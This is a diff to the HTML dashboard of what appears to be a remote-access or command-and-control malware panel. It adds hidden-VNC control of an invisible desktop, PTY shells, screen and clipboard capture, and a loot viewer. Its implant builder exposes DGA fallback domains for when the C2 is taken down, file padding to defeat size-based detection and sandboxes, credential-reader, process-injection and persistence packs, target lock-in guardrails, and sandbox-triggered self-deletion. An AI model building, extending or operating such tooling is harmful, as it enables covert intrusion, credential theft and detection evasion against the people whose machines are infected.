@@ -31,7 +31,7 @@
     <div style="display:flex;flex-direction:column;gap:14px;">
       <div class="form-group" style="margin-bottom:0">
         <label class="form-label">Server URL</label>
-        <input type="text" id="api-url" value="http://127.0.0.1:8080"
+        <input type="text" id="api-url" value=""
                class="form-input" autocomplete="url" spellcheck="false">
       </div>
       <div class="form-group" style="margin-bottom:0">
@@ -80,6 +80,15 @@
               onclick="window.Router.navigate('control',event)">
         <i class="fas fa-terminal"></i><span>Sessions</span>
       </button>
+      <button class="nav-item" data-page="hvnc"
+              title="Hidden virtual network computing: view and control an invisible desktop on a session"
+              onclick="window.Router.navigate('hvnc',event)">
+        <i class="fas fa-eye-slash"></i><span>Remote Desktop (HVNC)</span>
+      </button>
+      <button class="nav-item" data-page="remote"
+              onclick="window.Router.navigate('remote',event)">
+        <i class="fas fa-desktop"></i><span>Remote</span>
+      </button>
       <button class="nav-item" data-page="files"
               onclick="window.Router.navigate('files',event)">
         <i class="fas fa-folder-open"></i><span>Files</span>
@@ -110,9 +119,19 @@
               onclick="window.Router.navigate('builder',event)">
         <i class="fas fa-hammer"></i><span>Builder</span>
       </button>
+      <button class="nav-item" data-page="builds"
+              title="Build registry: every recorded build with download URLs"
+              onclick="window.Router.navigate('builds',event)">
+        <i class="fas fa-archive"></i><span>Builds</span>
+      </button>
       <button class="nav-item" data-page="extensions"
               onclick="window.Router.navigate('extensions',event)">
         <i class="fas fa-file-code"></i><span>Scripts</span>
+      </button>
+      <button class="nav-item" data-page="depot"
+              title="Dependency depot: the encrypted dep-pack store skeleton builds fetch from"
+              onclick="window.Router.navigate('depot',event)">
+        <i class="fas fa-cubes"></i><span>Depot</span>
       </button>
 
       <div class="nav-section-label">Logs</div>
@@ -136,6 +155,11 @@
               onclick="window.Router.navigate('iocs',event)">
         <i class="fas fa-bug"></i><span>Artifacts</span>
       </button>
+      <!-- A8: keyword alerts -->
+      <button class="nav-item" data-page="alerts"
+              onclick="window.Router.navigate('alerts',event)">
+        <i class="fas fa-bell"></i><span>Alerts</span>
+      </button>
     </nav>
 
     <div class="sidebar-footer">
@@ -144,6 +168,13 @@
           <i class="fas fa-user-circle" style="color:var(--accent);font-size:15px;"></i>
           <span></span>
         </div>
+        <!-- A8: alert bell with unread count -->
+        <button id="alert-bell" class="icon-btn alert-bell-btn"
+                onclick="window.Router.navigate('alerts',event)"
+                title="Keyword alerts" aria-label="Alerts: no unread">
+          <i class="fas fa-bell"></i>
+          <span id="alert-bell-badge" class="alert-badge hidden">0</span>
+        </button>
         <button id="theme-toggle" class="icon-btn" onclick="window.Theme.toggle()" title="Toggle theme">
           <i class="fas fa-circle-half-stroke"></i>
         </button>
@@ -168,6 +199,13 @@
       <div id="connection-status-mobile" class="status-row" style="font-size:11px;">
         <div class="status-dot disconnected"></div>
       </div>
+      <!-- A8: alert bell with unread count -->
+      <button id="alert-bell-mobile" class="icon-btn alert-bell-btn"
+              onclick="window.Router.navigate('alerts',event)"
+              title="Keyword alerts" aria-label="Alerts: no unread">
+        <i class="fas fa-bell"></i>
+        <span id="alert-bell-badge-mobile" class="alert-badge hidden">0</span>
+      </button>
       <button class="icon-btn" id="theme-toggle-mobile" onclick="window.Theme.toggle()">
         <i class="fas fa-circle-half-stroke"></i>
       </button>
@@ -443,8 +481,101 @@
       </div>
 
       <!-- ── FILES ──────────────────────────────────────────────────── -->
-      <div id="page-files" class="hidden" style="display:none;flex-direction:column;gap:14px;height:calc(100dvh - 120px);">
-        <div class="page-header" style="margin-bottom:0;">
+      <div id="page-remote" class="hidden">
+        <div class="page-header">
+          <div>
+            <h1 class="page-title">Remote Access</h1>
+            <p class="page-subtitle">Interactive PTY shells and live screen streaming</p>
+          </div>
+          <div class="page-actions">
+            <select id="remote-session-select" class="form-select" style="min-width:280px;width:auto;">
+              <option value="">Select session…</option>
+            </select>
+          </div>
+        </div>
+
+        <div style="display:flex;gap:8px;margin-bottom:10px;">
+          <button id="remote-tab-shell" class="btn btn-sm btn-primary"
+                  onclick="window.Remote.showTab('shell')"><i class="fas fa-terminal"></i> Shell (PTY)</button>
+          <button id="remote-tab-screen" class="btn btn-sm btn-ghost"
+                  onclick="window.Remote.showTab('screen')"><i class="fas fa-desktop"></i> Screen</button>
+        </div>
+
+        <!-- PTY shell pane -->
+        <div id="remote-pane-shell" style="display:flex;flex-direction:column;gap:10px;height:calc(100dvh - 250px);">
+          <div class="card" style="padding:10px;display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+            <select id="remote-shell-select" class="form-select" style="width:auto;">
+              <option value="powershell">powershell</option>
+              <option value="cmd">cmd</option>
+            </select>
+            <button class="btn btn-primary btn-sm" onclick="window.Remote.openPty()">
+              <i class="fas fa-plus"></i> Open PTY
+            </button>
+            <span id="remote-pty-list" style="flex:1;"></span>
+          </div>
+          <div id="remote-term-tabs" style="display:flex;gap:6px;flex-wrap:wrap;"></div>
+          <div id="remote-term-wrap" tabindex="0"
+               style="flex:1;overflow:hidden;background:#0d1117;border:1px solid #30363d;border-radius:8px;outline:none;cursor:text;">
+            <div id="remote-term-screen"
+                 style="font-family:'Cascadia Mono','JetBrains Mono',Consolas,monospace;font-size:13px;line-height:1.25;color:#c9d1d9;padding:6px;white-space:pre;height:100%;">
+              <div style="color:#6e7681;padding:8px;">Select a session, then Open PTY</div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Screen pane -->
+        <div id="remote-pane-screen" style="display:none;flex-direction:column;gap:10px;height:calc(100dvh - 250px);">
+          <div class="card" style="padding:10px;display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+            <label style="font-size:12px;color:#8b949e;">fps
+              <input id="remote-fps" type="number" class="form-input" value="5" min="1" max="30" style="width:64px;">
+            </label>
+            <label style="font-size:12px;color:#8b949e;">quality
+              <input id="remote-quality" type="number" class="form-input" value="60" min="1" max="100" style="width:70px;">
+            </label>
+            <button class="btn btn-primary btn-sm" onclick="window.Remote.startScreen()">
+              <i class="fas fa-play"></i> Start
+            </button>
+            <button id="remote-screen-stop-btn" class="btn btn-sm btn-ghost" style="display:none;color:#ff7b72;"
+                    onclick="window.Remote.stopScreen()">
+              <i class="fas fa-stop"></i> Stop
+            </button>
+            <span style="font-size:11px;color:#6e7681;margin-right:2px;">keys:</span><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Esc to the remote session" onclick="window.Remote.sendCombo([27])">Esc</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Tab to the remote session" onclick="window.Remote.sendCombo([9])">Tab</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Alt+Tab to the remote session" onclick="window.Remote.sendCombo([18,9])">Alt+Tab</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Alt+F4 to the remote session" onclick="window.Remote.sendCombo([18,115])">Alt+F4</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Ctrl+Esc to the remote session" onclick="window.Remote.sendCombo([17,27])">Ctrl+Esc</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Ctrl+Shift+Esc to the remote session" onclick="window.Remote.sendCombo([17,16,27])">Ctrl+Shift+Esc</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win to the remote session" onclick="window.Remote.sendCombo([91])">Win</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win+R to the remote session" onclick="window.Remote.sendCombo([91,82])">Win+R</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win+E to the remote session" onclick="window.Remote.sendCombo([91,69])">Win+E</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win+D to the remote session" onclick="window.Remote.sendCombo([91,68])">Win+D</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send PrtSc to the remote session" onclick="window.Remote.sendCombo([44])">PrtSc</button>
+            <span id="remote-stream-list" style="flex:1;"></span>
+            <button class="btn btn-sm btn-ghost" title="Expand the viewer to fill the screen (scales the image; never changes the remote resolution)"
+                    onclick="window.Remote.toggleScreenFullscreen()">
+              <i class="fas fa-expand"></i> Fullscreen
+            </button>
+          </div>
+          <div id="remote-screen-wrap" style="flex:1;overflow:auto;background:#000;border:1px solid #30363d;border-radius:8px;text-align:center;">
+            <canvas id="remote-screen-canvas" tabindex="0"
+                    style="max-width:100%;outline:none;cursor:crosshair;"></canvas>
+          </div>
+          <div class="card" style="padding:10px;">
+            <label style="font-size:12px;color:#8b949e;display:block;margin-bottom:6px;">Remote clipboard</label>
+            <textarea id="remote-clip-text" class="form-input form-mono" rows="2"
+                      placeholder="Text to push to / pull from the remote session clipboard"></textarea>
+            <div style="margin-top:6px;display:flex;gap:8px;align-items:center;">
+              <button class="btn btn-primary btn-sm" onclick="window.Remote.clipPush()"
+                      title="Copy the text above onto the remote session clipboard">
+                <i class="fas fa-upload"></i> Push
+              </button>
+              <button class="btn btn-ghost btn-sm" onclick="window.Remote.clipPull()"
+                      title="Fetch the remote session clipboard into the box above">
+                <i class="fas fa-download"></i> Pull
+              </button>
+              <span id="remote-clip-status" style="font-size:12px;color:#8b949e;"></span>
+            </div>
+          </div>
+          <style>
+            #remote-screen-wrap:fullscreen {{ display:flex; align-items:center; justify-content:center; overflow:hidden; border-radius:0; }}
+            #remote-screen-wrap:fullscreen #remote-screen-canvas {{ width:100vw; height:100vh; object-fit:contain; max-width:none; }}
+            #hvnc-view-card:fullscreen {{ display:flex; align-items:center; justify-content:center; background:#000; margin:0; overflow:hidden; }}
+            #hvnc-view-card:fullscreen #hvnc-canvas {{ width:100vw; height:100vh; object-fit:contain; }}
+          </style>
+        </div>
+      </div>
+
+      <div id="page-files" class="hidden" style="display:none;flex-direction:column;gap:14px;height:calc(100dvh - 120px);">  <div class="page-header" style="margin-bottom:0;">
           <div>
             <h1 class="page-title">File Browser</h1>
             <p class="page-subtitle">Interactive remote filesystem</p>
@@ -528,7 +659,7 @@
       </div>
 
       <!-- LOOT PREVIEW MODAL -->
-      <div id="loot-preview-modal"
+      <div id="loot-preview-modal" role="dialog" aria-modal="true" aria-label="Loot preview"
            class="hidden fixed inset-0 z-50 flex items-center justify-center bg-black/80 backdrop-blur-sm p-6">
         <div class="bg-gray-900 border border-gray-700 rounded-xl shadow-2xl
                     w-full max-w-4xl flex flex-col" style="max-height:90vh;">
@@ -536,7 +667,8 @@
                       border-b border-gray-700 bg-gray-800 rounded-t-xl">
             <span id="loot-preview-title" class="font-mono text-sm text-white truncate"></span>
             <button onclick="window.LootBrowser.closePreview()"
-                    class="text-gray-400 hover:text-white ml-4">
+                    class="text-gray-400 hover:text-white ml-4"
+                    title="Close preview (Escape)" aria-label="Close preview">
               <i class="fas fa-times"></i>
             </button>
           </div>
@@ -1032,8 +1164,9 @@
               <p class="text-gray-500 text-xs italic p-3 text-center">Loading…</p>
             </div>
           </div>
-          <!-- Right: editor -->
-          <div style="flex:1;display:flex;flex-direction:column;min-width:0;overflow:hidden;">
+          <!-- Right: editor - A8: drop a .rhai file here to load it -->
+          <div id="ext-editor-pane" title="Drop a .rhai file to load it into the editor"
+               style="flex:1;display:flex;flex-direction:column;min-width:0;overflow:hidden;">
             <div style="display:flex;align-items:center;gap:8px;padding:8px 12px;border-bottom:1px solid var(--border);flex-shrink:0;">
               <span id="ext-dir-label" class="text-gray-400 text-xs font-mono">extensions/</span>
               <input type="text" id="ext-name-input" placeholder="script_name"
@@ -1145,7 +1278,7 @@
               <div style="display:grid;grid-template-columns:repeat(3,1fr);gap:10px;">
                 <div>
                   <label class="form-label">Platform
-                    <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Target OS and architecture of the agent. musl builds are fully static and run on any distro — no glibc dependency — so pick 'Linux x64 (musl static)' when the target distro is unknown, old, or mixed. Windows-only formats (dll/service/shellcode) force this to Windows x64."></i>
+                    <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Target OS and architecture of the agent. musl builds are fully static and run on any distro - no glibc dependency - so pick 'Linux x64 (musl static)' when the target distro is unknown, old, or mixed. Windows-only formats (dll/service/shellcode) force this to Windows x64."></i>
                   </label>
                   <select id="builder-platform" class="form-select"
                           title="Target platform. musl = fully static Linux binary that runs on any distro.">
@@ -1321,11 +1454,51 @@
                 </div>
               </div>
 
+              <!-- ── DGA (domain generation) - collapsed by default ── -->
+              <div class="collapse-section">
+                <div class="collapse-header" onclick="window.BuilderManager.toggleSection('builder-dga-body', this)">
+                  <span>DGA <span style="color:var(--text-muted);font-weight:400;text-transform:none;letter-spacing:0;">(domain generation algorithm)</span>
+                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Domain generation algorithm baked into the agent (CLI --dga-seed and friends). When a seed is set, the agent derives extra C2 domains per time window instead of relying only on the configured endpoints - fallback infrastructure when the primary C2 is taken down. Window, count and TLDs are forwarded only alongside a seed."></i>
+                  </span>
+                  <i class="fas fa-chevron-down collapse-chevron"></i>
+                </div>
+                <div id="builder-dga-body" class="collapse-body hidden" style="display:flex;flex-direction:column;gap:10px;">
+                  <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;">
+                    <div>
+                      <label class="form-label">DGA seed <span style="color:var(--text-muted);font-weight:400;">(blank = DGA off)</span>
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="64-bit seed for the domain generator (CLI --dga-seed). Blank = no DGA; the other DGA fields are ignored without a seed."></i>
+                      </label>
+                      <input type="number" id="builder-dga-seed" min="0" class="form-input form-mono" title="64-bit DGA seed (CLI --dga-seed); blank disables DGA.">
+                    </div>
+                    <div>
+                      <label class="form-label">DGA window (s)
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Length of one DGA rotation window in seconds (CLI --dga-window, default 86400 = 1 day; server accepts 60-2592000)."></i>
+                      </label>
+                      <input type="number" id="builder-dga-window" value="86400" min="60" max="2592000" class="form-input" title="DGA window length in seconds (CLI --dga-window).">
+                    </div>
+                  </div>
+                  <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;">
+                    <div>
+                      <label class="form-label">DGA count
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Domains generated per window (CLI --dga-count, default 16; server accepts 1-256)."></i>
+                      </label>
+                      <input type="number" id="builder-dga-count" value="16" min="1" max="256" class="form-input" title="DGA domains per window (CLI --dga-count).">
+                    </div>
+                    <div>
+                      <label class="form-label">DGA TLDs <span style="color:var(--text-muted);font-weight:400;">(comma-separated)</span>
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="TLD list the generator picks from (CLI --dga-tlds, default com,net,org; up to 16 DNS labels)."></i>
+                      </label>
+                      <input type="text" id="builder-dga-tlds" value="com,net,org" class="form-input form-mono" title="Comma-separated TLD list for DGA (CLI --dga-tlds).">
+                    </div>
+                  </div>
+                </div>
+              </div>
+
               <!-- Build Options - collapsed by default -->
               <div class="collapse-section">
                 <div class="collapse-header" onclick="window.BuilderManager.toggleSection('builder-buildopts-body', this)">
                   <span>Build Options
-                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Post-processing switches. Bloat pads the artifact with random bytes up to the target size in MB to defeat size-based detection and some sandboxes. Kill date makes the agent self-terminate N days after the build (0 = never). Debug mode enables verbose agent-side logging — development use only, never deploy a debug build to a real target."></i>
+                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Post-processing switches. Bloat pads the artifact with random bytes up to the target size in MB to defeat size-based detection and some sandboxes. Kill date makes the agent self-terminate N days after the build (0 = never). Debug mode enables verbose agent-side logging - development use only, never deploy a debug build to a real target."></i>
                   </span>
                   <i class="fas fa-chevron-down collapse-chevron"></i>
                 </div>
@@ -1351,6 +1524,158 @@
                 Debug mode
               </label>
 
+                </div>
+              </div>
+
+              <!-- ── Dependency Packaging - collapsed by default ────── -->
+              <div class="collapse-section">
+                <div class="collapse-header" role="button" tabindex="0" aria-expanded="false" aria-controls="builder-deps-body"
+                     title="Expand or collapse the dependency packaging options"
+                     onclick="window.BuilderManager.toggleSection('builder-deps-body', this)"
+                     onkeydown="if(event.key==='Enter'||event.key===' '){event.preventDefault();window.BuilderManager.toggleSection('builder-deps-body', this);}">
+                  <span>Dependency Packaging
+                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Modular dependency packaging for the agent (CLI --full / --deps / --deps-preload / --dep-abi). The default is the SKELETON build: bare 'core' features, gated natives answer with a DEP_MISSING stub error. 'Full capability set' compiles every dep group in. Extra deps add cargo features or shorthands (ps, cred-native, injection, media); the special token mem-only compiles out the on-disk dep cache. Preload embeds depot deps (id@version) as an encrypted store."></i>
+                  </span>
+                  <i class="fas fa-chevron-down collapse-chevron"></i>
+                </div>
+                <div id="builder-deps-body" class="collapse-body hidden" style="display:flex;flex-direction:column;gap:10px;">
+                  <div style="display:flex;flex-direction:column;gap:8px;">
+                    <label class="check-label" title="Compile the agent with ALL dep capability groups (CLI --full: dep-cred-native + dep-injection + dep-media + dep-ps). Default off = skeleton build (core features only).">
+                      <input type="checkbox" id="builder-full">
+                      Full capability set <span style="color:var(--text-muted);font-size:11px;">(--full; default is the skeleton build)</span>
+                    </label>
+                    <label class="check-label" title="Deprecated no-op kept for old build scripts (CLI --skeleton): the skeleton is the default profile now. Use 'Full capability set' for the all-groups build.">
+                      <input type="checkbox" id="builder-skeleton">
+                      Skeleton profile <span style="color:var(--text-muted);font-size:11px;">(--skeleton; deprecated no-op - skeleton is the default)</span>
+                    </label>
+                    <label class="check-label" title="CI compile profile (CLI --ci-profile): thin LTO and 16 codegen units on the agent compile step for faster CI turnaround. The binary string surface is unchanged. CI use only - not for production builds.">
+                      <input type="checkbox" id="builder-ci-profile">
+                      CI compile profile <span style="color:var(--text-muted);font-size:11px;">(--ci-profile; faster compile, CI only)</span>
+                    </label>
+                    <label class="check-label" title="Console-subsystem agent for testing (CLI --console): attaches to the parent console so CI smoke tests can hold the agent via an SSH session. TEST BUILDS ONLY - never ship; console agents show a window and stderr.">
+                      <input type="checkbox" id="builder-console">
+                      Console subsystem <span style="color:var(--text-muted);font-size:11px;">(--console; test builds only, never ship)</span>
+                    </label>
+                  </div>
+                  <div>
+                    <label class="form-label">Extra deps <span style="color:var(--text-muted);font-weight:400;">(comma-separated, blank = none)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Extra cargo features or shorthands for the agent build (CLI --deps): ps, cred-native, injection, media or full dep-* feature names. The special token mem-only compiles out the on-disk dep cache (memory-only dep store)."></i>
+                    </label>
+                    <input type="text" id="builder-deps" placeholder="ps,media  |  mem-only" class="form-input form-mono" title="Comma-separated dep shorthands or cargo features (CLI --deps); 'mem-only' forces the memory-only dep store.">
+                  </div>
+                  <!-- ── Quick presets: the five default depot packs ── -->
+                  <div>
+                    <label class="form-label">Quick presets <span style="color:var(--text-muted);font-weight:400;">(default depot packs)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="The five packs the server auto-builds into the depot (src/server/depot_build.rs). Picking one appends its compile shorthand to Extra deps above - or, for embed-only packs, adds id@version to Preload deps."></i>
+                    </label>
+                    <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+                      <select id="builder-dep-preset" class="form-select" style="max-width:320px;"
+                              title="Known dep packs: psrunner, credpack, injectionpack, mediapack, persistpack">
+                        <option value="">Select a dep pack&hellip;</option>
+                        <option value="psrunner">psrunner - PowerShell exec (compile: ps)</option>
+                        <option value="credpack">credpack - credential readers (compile: cred-native)</option>
+                        <option value="injectionpack">injectionpack - injection helpers (compile: injection)</option>
+                        <option value="mediapack">mediapack - screenshot/clipboard (compile: media)</option>
+                        <option value="persistpack">persistpack - persistence scripts (embed only)</option>
+                      </select>
+                      <button type="button" class="btn btn-ghost btn-sm"
+                              title="Append the selected pack to the dep fields below"
+                              onclick="window.BuilderManager.applyDepPreset()">
+                        <i class="fas fa-plus"></i> Add
+                      </button>
+                    </div>
+                    <p style="font-size:11px;color:var(--text-muted);margin-top:6px;">
+                      <strong>Skeleton + selected packs:</strong> leave <em>Full capability set</em> off - the
+                      default skeleton build compiles only <span class="form-mono">core</span> plus the packs
+                      checked below. Every pack left out stays registered but answers calls with a
+                      <span class="form-mono">DEP_MISSING:&lt;dep id&gt;</span> stub until it is preloaded
+                      (Modules tab) or embedded here.
+                    </p>
+                  </div>
+                  <!-- Per-pack checkboxes: a structured editor over the Extra
+                       deps (--deps) and Preload deps (--deps-preload) fields.
+                       Both directions stay in sync (js/builder.js). -->
+                  <div>
+                    <label class="form-label">Dep packs <span style="color:var(--text-muted);font-weight:400;">(compile in and/or embed)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Compile = add the pack's cargo shorthand to --deps (native support built into the agent). Embed = add id@version to --deps-preload (encrypted store baked into the binary). persistpack has no compile group: embed only."></i>
+                    </label>
+                    <div style="display:flex;flex-direction:column;gap:6px;">
+                      <div class="check-label" style="display:flex;gap:14px;align-items:center;flex-wrap:wrap;">
+                        <span class="form-mono" style="min-width:120px;" title="PowerShell-backed exec natives">psrunner</span>
+                        <label class="check-label" title="Compile shorthand 'ps' into the build (--deps)">
+                          <input type="checkbox" id="builder-pack-psrunner-compile"
+                                 onchange="window.BuilderManager.setDepPack('psrunner','compile',this.checked)"> compile
+                        </label>
+                        <label class="check-label" title="Embed psrunner@1.0.0 as a preload dep (--deps-preload)">
+                          <input type="checkbox" id="builder-pack-psrunner-embed"
+                                 onchange="window.BuilderManager.setDepPack('psrunner','embed',this.checked)"> embed
+                        </label>
+                      </div>
+                      <div class="check-label" style="display:flex;gap:14px;align-items:center;flex-wrap:wrap;">
+                        <span class="form-mono" style="min-width:120px;" title="Browser vault / credential-file readers">credpack</span>
+                        <label class="check-label" title="Compile shorthand 'cred-native' into the build (--deps)">
+                          <input type="checkbox" id="builder-pack-credpack-compile"
+                                 onchange="window.BuilderManager.setDepPack('credpack','compile',this.checked)"> compile
+                        </label>
+                        <label class="check-label" title="Embed credpack@1.0.0 as a preload dep (--deps-preload)">
+                          <input type="checkbox" id="builder-pack-credpack-embed"
+                                 onchange="window.BuilderManager.setDepPack('credpack','embed',this.checked)"> embed
+                        </label>
+                      </div>
+                      <div class="check-label" style="display:flex;gap:14px;align-items:center;flex-wrap:wrap;">
+                        <span class="form-mono" style="min-width:120px;" title="Process-injection helpers">injectionpack</span>
+                        <label class="check-label" title="Compile shorthand 'injection' into the build (--deps)">
+                          <input type="checkbox" id="builder-pack-injectionpack-compile"
+                                 onchange="window.BuilderManager.setDepPack('injectionpack','compile',this.checked)"> compile
+                        </label>
+                        <label class="check-label" title="Embed injectionpack@1.0.0 as a preload dep (--deps-preload)">
+                          <input type="checkbox" id="builder-pack-injectionpack-embed"
+                                 onchange="window.BuilderManager.setDepPack('injectionpack','embed',this.checked)"> embed
+                        </label>
+                      </div>
+                      <div class="check-label" style="display:flex;gap:14px;align-items:center;flex-wrap:wrap;">
+                        <span class="form-mono" style="min-width:120px;" title="Screenshot / clipboard / media helpers">mediapack</span>
+                        <label class="check-label" title="Compile shorthand 'media' into the build (--deps)">
+                          <input type="checkbox" id="builder-pack-mediapack-compile"
+                                 onchange="window.BuilderManager.setDepPack('mediapack','compile',this.checked)"> compile
+                        </label>
+                        <label class="check-label" title="Embed mediapack@1.0.0 as a preload dep (--deps-preload)">
+                          <input type="checkbox" id="builder-pack-mediapack-embed"
+                                 onchange="window.BuilderManager.setDepPack('mediapack','embed',this.checked)"> embed
+                        </label>
+                      </div>
+                      <div class="check-label" style="display:flex;gap:14px;align-items:center;flex-wrap:wrap;">
+                        <span class="form-mono" style="min-width:120px;" title="Persistence scripts (no compile group)">persistpack</span>
+                        <label class="check-label" style="opacity:.5;" title="persistpack has no cargo feature group - it ships as depot scripts only; use embed">
+                          <input type="checkbox" id="builder-pack-persistpack-compile" disabled> compile
+                        </label>
+                        <label class="check-label" title="Embed persistpack@1.0.0 as a preload dep (--deps-preload)">
+                          <input type="checkbox" id="builder-pack-persistpack-embed"
+                                 onchange="window.BuilderManager.setDepPack('persistpack','embed',this.checked)"> embed
+                        </label>
+                      </div>
+                    </div>
+                  </div>
+                  <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;">
+                    <div>
+                      <label class="form-label">Preload deps <span style="color:var(--text-muted);font-weight:400;">(id@version list)</span>
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Depot deps baked into the agent as an encrypted preload store (CLI --deps-preload), e.g. keyring@1.2.0,proc-hide@0.3. Read from the depot dir at build time."></i>
+                      </label>
+                      <input type="text" id="builder-deps-preload" placeholder="keyring@1.2.0,proc-hide@0.3" class="form-input form-mono" title="Comma-separated id@version depot deps to embed (CLI --deps-preload).">
+                    </div>
+                    <div>
+                      <label class="form-label">Depot dir <span style="color:var(--text-muted);font-weight:400;">(server path, blank = $RCM_DEPOT_DIR)</span>
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Server-side depot directory the preload deps are read from (CLI --deps-preload-dir); blank = $RCM_DEPOT_DIR on the server."></i>
+                      </label>
+                      <input type="text" id="builder-deps-preload-dir" placeholder="/srv/rcm/depot" class="form-input form-mono" title="Server-side depot directory for preload deps (CLI --deps-preload-dir).">
+                    </div>
+                  </div>
+                  <div>
+                    <label class="form-label">Dep ABI version <span style="color:var(--text-muted);font-weight:400;">(x.y.z, blank = 1.0.0)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Dependency ABI version stamped into the agent (CLI --dep-abi). The agent reports it at check-in; the server rejects deps whose min_agent_abi exceeds it."></i>
+                    </label>
+                    <input type="text" id="builder-dep-abi" placeholder="1.0.0" class="form-input form-mono" title="Dependency ABI version, strict x.y.z (CLI --dep-abi).">
+                  </div>
                 </div>
               </div>
 
@@ -1417,7 +1742,7 @@
                   <div class="artifact-sub-collapse">
                     <div class="collapse-header" style="border:1px solid var(--border);margin:0;" onclick="window.BuilderManager.toggleSection('builder-tls-body', this)">
                       <span>Custom TLS certs bundle <span style="color:var(--text-muted);font-weight:400;text-transform:none;letter-spacing:0;">(optional - all three files required)</span>
-                        <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Replaces the mTLS identity compiled into the agent: CA certificate, client certificate, and DER-encoded client key. All three files are required together — a partial bundle is rejected before the build starts. Stock certificates are restored after the build so later builds keep working."></i>
+                        <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Replaces the mTLS identity compiled into the agent: CA certificate, client certificate, and DER-encoded client key. All three files are required together - a partial bundle is rejected before the build starts. Stock certificates are restored after the build so later builds keep working."></i>
                       </span>
                       <i class="fas fa-chevron-down collapse-chevron"></i>
                     </div>
@@ -1480,7 +1805,7 @@
               <div class="collapse-section">
                 <div class="collapse-header" onclick="window.BuilderManager.toggleSection('builder-guardrails-body', this)">
                   <span>Execution Guardrails
-                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Build-time target lock-in: the agent silently decoy-exits unless every configured constraint matches at runtime — domain glob (e.g. CORP*), hostname glob (e.g. DESKTOP-*), the active-hours window in target-local time, 'not running as SYSTEM/root', and the parent-process allowlist (Windows). Works on every platform; use it to keep an implant from executing outside the intended environment."></i>
+                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Build-time target lock-in: the agent silently decoy-exits unless every configured constraint matches at runtime - domain glob (e.g. CORP*), hostname glob (e.g. DESKTOP-*), the active-hours window in target-local time, 'not running as SYSTEM/root', and the parent-process allowlist (Windows). Works on every platform; use it to keep an implant from executing outside the intended environment."></i>
                   </span>
                   <i class="fas fa-chevron-down collapse-chevron"></i>
                 </div>
@@ -1528,11 +1853,46 @@
                 </div>
               </div>
 
+              <!-- ── Sandbox & Self-Defense - collapsed by default ───── -->
+              <div class="collapse-section">
+                <div class="collapse-header" onclick="window.BuilderManager.toggleSection('builder-selfdefense-body', this)">
+                  <span>Sandbox &amp; Self-Defense
+                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="What the baked-in agent does when its VM/sandbox checks trip (CLI --sandbox-policy / --decoy-message / --self-delete-on-detection). A baked policy WINS over the agent config file and the RCM_SANDBOX_POLICY env var; 'Allow VMs' (Advanced) forces the policy to ignore."></i>
+                  </span>
+                  <i class="fas fa-chevron-down collapse-chevron"></i>
+                </div>
+                <div id="builder-selfdefense-body" class="collapse-body hidden" style="display:flex;flex-direction:column;gap:10px;">
+                  <div>
+                    <label class="form-label">Sandbox policy <span style="color:var(--text-muted);font-weight:400;">(baked in; blank = runtime config decides)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Action when the sandbox/VM check trips (CLI --sandbox-policy): decoy = print the decoy message and exit 1; quiet-exit = silent exit 0; self-remove = delete own binary and exit 0; ignore = keep running. Blank leaves the agent config file and RCM_SANDBOX_POLICY in control."></i>
+                    </label>
+                    <select id="builder-sandbox-policy" class="form-select"
+                            title="Baked sandbox trip policy (CLI --sandbox-policy); blank = runtime layers decide.">
+                      <option value="">Runtime default (config file / env)</option>
+                      <option value="decoy">decoy (print decoy message, exit 1)</option>
